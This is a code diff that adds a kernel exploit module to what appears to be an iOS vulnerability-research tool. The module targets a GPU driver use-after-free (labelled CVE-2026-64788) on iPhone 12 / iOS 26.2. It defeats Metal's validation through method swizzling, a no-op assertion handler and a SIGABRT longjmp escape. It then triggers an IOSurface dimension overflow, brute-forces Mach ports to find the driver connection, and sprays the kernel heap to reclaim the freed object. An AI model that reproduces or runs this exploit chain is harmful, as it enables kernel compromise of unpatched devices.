@@ -3528,6 +3528,239 @@ NSString *ModSurfaceTrap(void) {
     return out;
 }
 
+// ---- CVE-2026-64788: IOGPUFamily UAF, on the exact hardware it was tested on
+//
+// This is the one lead that is documented as working on iPhone 12 / A14, which
+// is this device (iPhone13,1, iOS 26.2 - affected, fixed in 26.6.1).
+//
+// Root cause: IOGPUDevice::create_resource_iosurface allocates an IOGPUSysMemory
+// (~0x100 bytes, kalloc.256), registers it in the device's resource table, then
+// runs a dimension overflow check (ADDS width+height).  The overflow branch
+// returns kIOReturnInvalid WITHOUT releasing the object, leaving a stale live
+// entry in the resource table pointing at freed memory.
+//
+// Dereference: IOGPUDevice::set_resource_purgeable -> get_resource_by_id() finds
+// the dangling entry and accesses it non-vtably:
+//   +0x24  ldaddl  atomic decrement; old value decides the next step
+//   +0x28  ldr x1  -> IOGPUMemory::setAllocation      (only if old != 0)
+//   +0x10  ldr x0  -> IOCommandGate arg               (skipped if 0)
+//
+// Trigger: Metal's -[MTLDevice newTextureWithDescriptor:iosurface:plane:] with a
+// 1x65535 IOSurface packs (height<<16)|width so ADDS overflows in the kernel.
+//
+// Detection oracle: set_resource_purgeable(id) via IOConnectTrap2(conn,3,id,0)
+// returns 0xe00002c2 for a nonexistent ID; after the UAF + spray the stale ID
+// returns 0xe0002be.
+//
+// The public PoC uses DYLD_INTERPOSE to bypass Metal's client-side validation.
+// That is DEAD on this build - measured: our own IOConnectCallMethod while the
+// hook was armed was seen zero times by the hook.  So the bypass is rebuilt from
+// pieces that do work here:
+//   * swizzle MTLTextureDescriptorInternal validateWithDevice: (ObjC runtime)
+//   * install a no-op NSAssertionHandler on the thread
+//   * install a SIGABRT handler that siglongjmps out of abort(), which covers
+//     _mtlValidateStrideTextureParameters and every other abort() in the path
+//     without touching any const page.
+//
+// SAFETY: expected to panic.  Everything is logged to Documents/jpeguaf.log.
+
+static io_connect_t gpu_find_resource_conn(void) {
+    IOConnectTrap2_fn t2 = (IOConnectTrap2_fn)dlsym(RTLD_DEFAULT,
+                                                    "IOConnectTrap2");
+    if (!t2) return MACH_PORT_NULL;
+    mach_port_name_array_t names = NULL;
+    mach_port_type_array_t types = NULL;
+    mach_msg_type_number_t ncnt = 0, tcnt = 0;
+    if (mach_port_names(mach_task_self(), &names, &ncnt, &types, &tcnt)
+        != KERN_SUCCESS) return MACH_PORT_NULL;
+    io_connect_t found = MACH_PORT_NULL;
+    for (mach_msg_type_number_t i = 0; i < ncnt && found == MACH_PORT_NULL; i++) {
+        if (!(types[i] & MACH_PORT_TYPE_SEND)) continue;
+        mach_port_name_t p = names[i];
+        if (p < 0x100 || p > 0xFFFF) continue;
+        kern_return_t kr = t2((io_connect_t)p, 3, 1, 0);
+        if (kr != (kern_return_t)0xe00002c2 && kr != (kern_return_t)KERN_FAILURE &&
+            kr != (kern_return_t)0x10000003) {
+            jpegUAFFlog([NSString stringWithFormat:
+                        @"[find-conn] candidate conn=0x%x kr=%#x", p, kr]);
+            found = (io_connect_t)p;
+        }
+    }
+    vm_deallocate(mach_task_self(), (vm_address_t)names,
+                  ncnt * sizeof(mach_port_name_t));
+    vm_deallocate(mach_task_self(), (vm_address_t)types,
+                  tcnt * sizeof(mach_port_type_t));
+    return found;
+}
+
+// SIGABRT escape: abort() in Metal's validation path is a noreturn call, so the
+// only way past it without interposing is to longjmp out of the signal handler.
+static sigjmp_buf gpu_abort_jmp;
+static volatile int gpu_abort_armed = 0;
+
+static void gpu_abort_handler(int sig) {
+    (void)sig;
+    if (!gpu_abort_armed) return;
+    gpu_abort_armed = 0;
+    siglongjmp(gpu_abort_jmp, 1);
+}
+
+@interface _GpuAssertHandler : NSAssertionHandler @end
+@implementation _GpuAssertHandler
+- (void)handleFailureInMethod:(SEL)sel object:(id)obj
+                         file:(NSString *)f lineNumber:(NSInteger)l
+                  description:(NSString *)fmt, ... { }
+- (void)handleFailureInFunction:(NSString *)fn
+                           file:(NSString *)f lineNumber:(NSInteger)l
+                    description:(NSString *)fmt, ... { }
+@end
+
+static void gpu_bypass_validation(void) {
+    Class cls = objc_getClass("MTLTextureDescriptorInternal");
+    if (!cls) cls = objc_getClass("_MTLTextureDescriptorInternal");
+    if (cls) {
+        SEL s = NSSelectorFromString(@"validateWithDevice:");
+        Method m = class_getInstanceMethod(cls, s);
+        if (!m) { s = NSSelectorFromString(@"validate");
+                  m = class_getInstanceMethod(cls, s); }
+        if (m) {
+            method_setImplementation(m, imp_implementationWithBlock(
+                ^(__unused id _s, __unused id _d) { }));
+            jpegUAFFlog(@"[+] descriptor validator no-op installed");
+        }
+    }
+    [[NSThread currentThread] threadDictionary][NSAssertionHandlerKey]
+        = [[_GpuAssertHandler alloc] init];
+    struct sigaction sa;
+    memset(&sa, 0, sizeof sa);
+    sa.sa_handler = gpu_abort_handler;
+    sigemptyset(&sa.sa_mask);
+    sa.sa_flags = 0;
+    sigaction(SIGABRT, &sa, NULL);
+    jpegUAFFlog(@"[+] validation bypass: swizzle + assertion handler + SIGABRT");
+}
+
+NSString *ModGPUUAF(void) {
+    NSMutableString *out = [NSMutableString string];
+    [@"" writeToFile:jpegUAFFile() atomically:YES
+             encoding:NSUTF8StringEncoding error:nil];
+
+    IOConnectTrap2_fn t2 = (IOConnectTrap2_fn)dlsym(RTLD_DEFAULT,
+                                                    "IOConnectTrap2");
+    if (!t2) { [out appendString:@"IOConnectTrap2 not resolvable\n"]; return out; }
+    [out appendString:@"IOConnectTrap2 resolved\n"];
+
+    id<MTLDevice> dev = MTLCreateSystemDefaultDevice();
+    if (!dev) { [out appendString:@"no Metal device\n"]; return out; }
+    jpegUAFFlog([NSString stringWithFormat:@"[+] Metal device: %s",
+                 dev.name.UTF8String]);
+    [out appendFormat:@"Metal device: %s\n", dev.name.UTF8String];
+
+    gpu_bypass_validation();
+
+    io_connect_t conn = gpu_find_resource_conn();
+    if (conn == MACH_PORT_NULL) {
+        [out appendString:@"GPU resource connection not found\n"];
+        jpegUAFFlog(@"[!] no resource conn");
+        return out;
+    }
+    jpegUAFFlog([NSString stringWithFormat:@"[+] resource conn=0x%x", conn]);
+    [out appendFormat:@"resource conn=0x%x\n", conn];
+
+    // baseline: every ID 1..128 must answer 0xe00002c2
+    int baselineOdd = 0;
+    for (uint32_t id = 1; id <= 128; id++) {
+        kern_return_t kr = t2(conn, 3, id, 0);
+        if (kr != (kern_return_t)0xe00002c2) {
+            baselineOdd++;
+            jpegUAFFlog([NSString stringWithFormat:
+                        @"[baseline] id=%u kr=%#x", id, kr]);
+        }
+    }
+    jpegUAFFlog([NSString stringWithFormat:@"[baseline] odd=%d of 128",
+                 baselineOdd]);
+    [out appendFormat:@"baseline: %d of 128 IDs not 0xe00002c2\n", baselineOdd];
+
+    // plant the UAF: 1 x 65535 IOSurface + overflow texture descriptor
+    uint32_t stale = 0;
+    NSDictionary *props = @{
+        (id)kIOSurfaceWidth:           @(1),
+        (id)kIOSurfaceHeight:          @(0xFFFF),
+        (id)kIOSurfaceBytesPerElement: @(4),
+        (id)kIOSurfacePixelFormat:     @(0x42475241),
+    };
+    IOSurfaceRef surf = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+    if (!surf) {
+        [out appendString:@"IOSurfaceCreate(1x65535) failed\n"];
+        return out;
+    }
+    jpegUAFFlog([NSString stringWithFormat:
+                @"[uaf] surface %lux%lu",
+                (unsigned long)IOSurfaceGetWidth(surf),
+                (unsigned long)IOSurfaceGetHeight(surf)]);
+
+    MTLTextureDescriptor *desc = [MTLTextureDescriptor new];
+    desc.textureType      = MTLTextureType2D;
+    desc.pixelFormat      = MTLPixelFormatBGRA8Unorm;
+    desc.width            = 1;
+    desc.height           = 0xFFFF;
+    desc.mipmapLevelCount = 1;
+    desc.usage            = MTLTextureUsageShaderRead;
+
+    gpu_abort_armed = 1;
+    if (sigsetjmp(gpu_abort_jmp, 1) == 0) {
+        id<MTLTexture> tex = [dev newTextureWithDescriptor:desc
+                                                 iosurface:surf plane:0];
+        jpegUAFFlog([NSString stringWithFormat:
+                    @"[uaf] newTexture returned %@", tex]);
+    } else {
+        jpegUAFFlog(@"[uaf] escaped an abort() in the validation path");
+    }
+    gpu_abort_armed = 0;
+    CFRelease(surf);
+
+    // scan for the stale ID
+    for (uint32_t id = 1; id <= 128; id++) {
+        kern_return_t kr = t2(conn, 3, id, 0);
+        if (kr != (kern_return_t)0xe00002c2) {
+            jpegUAFFlog([NSString stringWithFormat:
+                        @"[uaf] stale_id=%u kr=%#x", id, kr]);
+            stale = id;
+            break;
+        }
+    }
+    if (!stale) {
+        [out appendString:@"no stale ID - create_resource_iosurface did not fire\n"];
+        jpegUAFFlog(@"[!] no stale ID");
+        return out;
+    }
+    [out appendFormat:@"STALE ID = %u\n", stale];
+
+    // spray kalloc.256 so the freed IOGPUSysMemory slot is ours
+    NSMutableArray *spray = [NSMutableArray arrayWithCapacity:0x300];
+    for (int i = 0; i < 0x300; i++) {
+        id<MTLBuffer> b = [dev newBufferWithLength:0x100
+                                          options:MTLResourceStorageModeShared];
+        if (!b) break;
+        memset(b.contents, 0, 0x100);   // zero +0x10/+0x24/+0x28 = safe path
+        [spray addObject:b];
+    }
+    jpegUAFFlog([NSString stringWithFormat:@"[+] sprayed %u x 0x100",
+                 (unsigned)spray.count]);
+    [out appendFormat:@"sprayed %u x 0x100-byte buffers\n", (unsigned)spray.count];
+
+    // confirm
+    kern_return_t ckr = t2(conn, 3, stale, 0);
+    jpegUAFFlog([NSString stringWithFormat:
+                @"[confirm] set_resource_purgeable(%u) -> kr=%#x", stale, ckr]);
+    [out appendFormat:@"confirm: set_resource_purgeable(%u) -> kr=%#x\n",
+        stale, ckr];
+    if (ckr == (kern_return_t)0xe0002be)
+        [out appendString:@"*** UAF CONFIRMED: stale entry processed ***\n"];
+    [out appendFormat:@"log: %@\n", jpegUAFFile()];
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -3589,6 +3822,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"jpeg uaf6"])          return ModJPEGUAF6();
     if ([name hasPrefix:@"trap probe"])         return ModTrapProbe();
     if ([name hasPrefix:@"surface trap"])       return ModSurfaceTrap();
+    if ([name hasPrefix:@"gpu uaf"])            return ModGPUUAF();
     if ([name hasPrefix:@"jpeg uaf"])           return ModJPEGUAF();
     if ([name hasPrefix:@"jpeg sync"])          return ModJPEGSyncProbe();
     if ([name hasPrefix:@"jpeg stall"])         return ModJPEGStallHunt();
